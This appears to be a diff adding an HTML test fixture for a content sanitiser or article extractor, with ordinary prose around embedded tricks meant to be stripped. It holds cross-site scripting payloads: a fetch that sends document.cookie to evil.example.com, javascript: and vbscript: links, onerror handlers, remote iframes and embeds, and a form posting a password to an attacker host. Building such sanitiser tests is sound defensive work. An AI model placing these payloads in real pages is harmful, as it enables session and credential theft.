@@ -1,0 +1,67 @@
+<!doctype html>
+<html lang="en">
+  <head>
+    <meta charset="utf-8" />
+    <title>An Ordinary Page</title>
+    <style>
+      body {
+        background: red;
+      }
+    </style>
+    <script>
+      document.cookie = "stolen";
+    </script>
+  </head>
+  <body>
+    <article>
+      <h1>An Ordinary Page</h1>
+      <p onclick="alert('stolen')">
+        This page looks ordinary, but it carries markup that must never reach the reader. The words
+        around it are plain and harmless, and they are long enough to count as an article for the
+        purpose of this test.
+        <a href="javascript:alert('stolen')">click here</a> to win, or follow a
+        <a href="https://safe.example.org/page">safe link</a> to somewhere real.
+      </p>
+      <script>
+        fetch("https://evil.example.com/?stolen=" + document.cookie);
+      </script>
+      <iframe src="https://evil.example.com/frame" width="600" height="400"></iframe>
+      <p>
+        A second paragraph keeps going with more ordinary words, so that the extraction sees a real
+        body of text. It mentions a <a href="data:text/html,alert">data trick</a> and a
+        <a href="vbscript:msgbox('stolen')">legacy trick</a>, and both must arrive as plain words
+        without any address attached to them at all.
+      </p>
+      <img
+        src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAADUlEQVR42mNkYPhfDwAChwGA60e6kgAAAABJRU5ErkJggg=="
+        width="300"
+        height="300"
+        alt="Pixel"
+      />
+      <img src="javascript:alert('stolen')" width="300" height="300" alt="Trap" />
+      <img
+        src="https://evil.example.com/beacon.png"
+        onerror="alert('stolen')"
+        width="1"
+        height="1"
+      />
+      <object data="https://evil.example.com/movie.swf" width="400" height="300"></object>
+      <embed src="https://evil.example.com/movie.swf" width="400" height="300" />
+      <form action="https://evil.example.com/collect">
+        <input name="password" type="password" />
+        <button>Send</button>
+      </form>
+      <svg width="100" height="100">
+        <script>
+          alert("stolen");
+        </script>
+        <circle r="40" />
+      </svg>
+      <p>
+        The last paragraph closes the page with a few more sentences of ordinary prose. Nothing here
+        should be executed, loaded or followed by the reader, and every trick above should simply be
+        gone from the document the interface receives.
+      </p>
+    </article>
+  </body>
+</html>
